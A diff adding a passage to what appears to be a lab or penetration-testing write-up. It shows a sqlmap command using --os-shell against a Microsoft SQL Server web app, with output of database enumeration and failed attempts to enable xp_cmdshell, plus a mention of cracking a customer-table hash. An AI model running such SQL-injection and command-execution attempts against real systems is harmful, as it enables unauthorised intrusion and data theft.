@@ -196,5 +196,38 @@ This is the same hash value, so ill attempt to crack it!
 
 I dont think this hash will be helpful anyways since this is from a customers table
 
-After looking around i dont think there is anything in t
+After looking around i dont think there is anything in this database, i think the next step will be interacting with my current permissions
+
+```python
+❯❯❯ sqlmap -r request.txt --level=4 --risk=3 --flush-session --dbs --batch --os-shell 
+
+[18:14:23] [INFO] testing Microsoft SQL Server
+[18:14:23] [INFO] confirming Microsoft SQL Server
+[18:14:24] [INFO] the back-end DBMS is Microsoft SQL Server
+web server operating system: Windows 2016 or 10 or 2019 or 2022 or 11
+web application technology: ASP.NET, ASP.NET 4.0.30319, Microsoft IIS 10.0
+back-end DBMS: Microsoft SQL Server 2022
+[18:14:24] [INFO] fetching database names
+available databases [5]:
+[*] GearVaultShop
+[*] master
+[*] model
+[*] msdb
+[*] tempdb
+
+[18:14:24] [INFO] testing if current user is DBA
+[18:14:24] [WARNING] functionality requested probably does not work because the current session user is not a database administrator. You can try to use option '--dbms-cred' to execute statements as a DBA user if you were able to extract and crack a DBA password by any mean
+[18:14:24] [INFO] checking if xp_cmdshell extended procedure is available, please wait..
+xp_cmdshell extended procedure does not seem to be available. Do you want sqlmap to try to re-enable it? [Y/n] Y
+[18:14:24] [WARNING] xp_cmdshell re-enabling failed
+[18:14:24] [INFO] creating xp_cmdshell with sp_OACreate
+[18:14:25] [WARNING] xp_cmdshell creation failed, probably because sp_OACreate is disabled
+[18:14:25] [CRITICAL] unable to proceed without xp_cmdshell
+[18:14:25] [WARNING] HTTP error codes detected during run:
+500 (Internal Server Error) - 38 times
+
+[*] ending @ 18:14:25 /2026-12-03/
+```
+
+As seen here i cannot 
 
